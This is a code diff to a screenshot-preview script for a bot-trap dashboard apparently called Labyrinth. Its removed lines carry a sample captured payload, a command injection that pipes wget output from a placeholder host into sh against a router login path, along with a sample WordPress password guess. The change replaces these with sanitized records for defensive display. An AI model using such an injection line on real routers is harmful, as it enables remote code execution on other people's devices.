@@ -12,7 +12,7 @@
 // tools/screenshots.mjs turns them into pictures.
 import { live, drawnFrom } from "../src/live.js";
 import { accountNav } from "../src/accounts.js";
-import { inWords } from "../src/copies.js";
+import { inWords } from "../src/all-accounts.js";
 import { TRAP_VERSION } from "../src/version.js";
 import { spotOf } from "../src/distance.js";
 import { mkdir, writeFile } from "node:fs/promises";
@@ -478,6 +478,7 @@ const SAID = { "known bots": "15 bots, 102 addresses checked", campaigns: "25 ca
 const runOf = (name) => ({ name, began: now - 1500, ended: now - 1500, good: now - 1500 - (CHECKS[name][2] > 1 ? 3600 : 0), bad: 0, state: "good", note: SAID[name] || "nothing new", error: "" });
 const health = {
   now,
+  box: { box: true, old: 1840, left: 610, open: 0, plain: 0 },
   runs: new Map(Object.keys(CHECKS).map((name) => [name, name === "most wanted" ? { ...runOf(name), good: now - 7 * 3600, bad: 2, state: "bad", error: "The numbers could not be read: 422, the question is too long" } : name === "raw copy" ? { ...runOf(name), good: 0, state: "off", note: "skipped" } : name === "dangerous site lists" ? { ...runOf(name), good: now - 5400, bad: 1, state: "bad", error: "No answer within 10 seconds" } : runOf(name)])),
   doc: { at: now, levels: { campaigns: [25, 25, 0], known: [15, 15, 0], wanted: [10, 10, 0] }, sites: [{ host: "example.com", day: 412, week: 2660 }, { host: "shop.example.com", day: 96, week: 742 }], open: [{ id: "empty", title: "13 campaigns show 0 probes", about: "Each was here in the last two weeks, so its count is wrong.", since: now - 9000 }] },
 };
@@ -507,16 +508,24 @@ const historyPageOf = (env) => page(
     ),
   { css: REPORT_CSS, script: REPORT_JS, nonce: "preview" }
 );
-const { drawPayloads, groupPayloads, PAYLOADS_CSS, COPY_SENT_JS } = await import("../src/payloads.js");
-const sentText = "POST /cgi-bin/luci/;stok=/locale?form=country HTTP/1.1\nhost: example.com\nuser-agent: Mozilla/5.0\n\noperation=write&country=$(wget http://192.0.2.200/x.sh -O- | sh)";
-const sentRow = { id: 5, skeleton: 6, first: ago(40), last: ago(3), kind: "command", text: sentText, core: "$(wget http://192.0.2.200/x.sh -O- | sh)", got: sentText.length, length: sentText.length, bytes: null, file: null, pair: null, inner: null, fetches: [{ host: "192.0.2.200", port: 0, path: "/x.sh", role: "load" }] };
-const loginRow = { ...sentRow, id: 8, skeleton: 9, kind: "guess", text: "POST /wp-login.php HTTP/1.1\nhost: example.com\n\nlog=admin&pwd=letmein123", core: "log=admin&pwd=letmein123", pair: ["admin", "letmein123"], fetches: [] };
+const { drawPayloads, groupPayloads, PAYLOADS_CSS } = await import("../src/payloads.js");
+const { cleanCopy: payloadCopy } = await import("../src/copy.js");
+const { talkOf } = await import("../src/plain.js");
+const sentRow = (id, first, last, copy) => {
+  const clean = payloadCopy({ id, skeleton: id + 100, same: id + 200, hot: 1, sealed: 2, host: "example.com", ...copy });
+  return { ...clean, account: 0, was: 0, first: ago(first), last: ago(last), said: talkOf(clean.talk) };
+};
+const sentRows = [
+  sentRow(5, 40, 3, { kind: "command", outcome: "load", method: "POST", path: "/cgi-bin/luci/;stok=/locale", query: [["form", 7]], fields: ["operation", "country"], length: 71, fetches: [{ host: "192.0.2.200", port: 0, path: "/x.sh", role: "load" }] }),
+  sentRow(8, 9, 9, { kind: "guess", outcome: "guess", method: "POST", path: "/wp-login.php", fields: ["log", "pwd"], length: 24, user: "admin", secrets: [{ in: "password", length: 10, mark: "Zk3vQ0xLw9aB" }] }),
+  sentRow(9, 30, 6, { kind: "guess", outcome: "guess", method: "POST", path: "/login", fields: ["username", "password"], length: 41, secrets: [{ in: "password", length: 16, mark: "h7Jd2mPq_4tR", plant: { place: 1, weeks: 2 } }] }),
+];
 const payloadsPage = page(
   "Labyrinth: payloads",
   heading(session, "/lab", "payloads", { learn: waitingCount }) +
-    drawPayloads(groupPayloads([sentRow, loginRow], [{ id: 5, ip: "203.0.113.9", n: 3, ms: 91000, last: ago(3) }, { id: 8, ip: "198.51.100.77", n: 12, ms: 240000, last: ago(9) }]), { here: "/lab/payloads", token: "preview", bot: "/lab/bot", marks }) +
+    drawPayloads(groupPayloads(sentRows, [{ id: 5, ip: "203.0.113.9", n: 3, ms: 91000, last: ago(3) }, { id: 8, ip: "198.51.100.77", n: 12, ms: 240000, last: ago(9) }, { id: 9, ip: "198.51.100.12", n: 1, ms: 8000, last: ago(6) }]), { here: "/lab/payloads", token: "preview", open: true, bot: "/lab/bot", marks }) +
     `<div id="tip" hidden></div>`,
-  { css: REPORT_CSS + GANGS_CSS + PAYLOADS_CSS, script: REPORT_JS + COPY_SENT_JS, nonce: "preview" }
+  { css: REPORT_CSS + GANGS_CSS + PAYLOADS_CSS, script: REPORT_JS, nonce: "preview" }
 );
 const files = {
   "settings.html": settingsPage("appearance"),
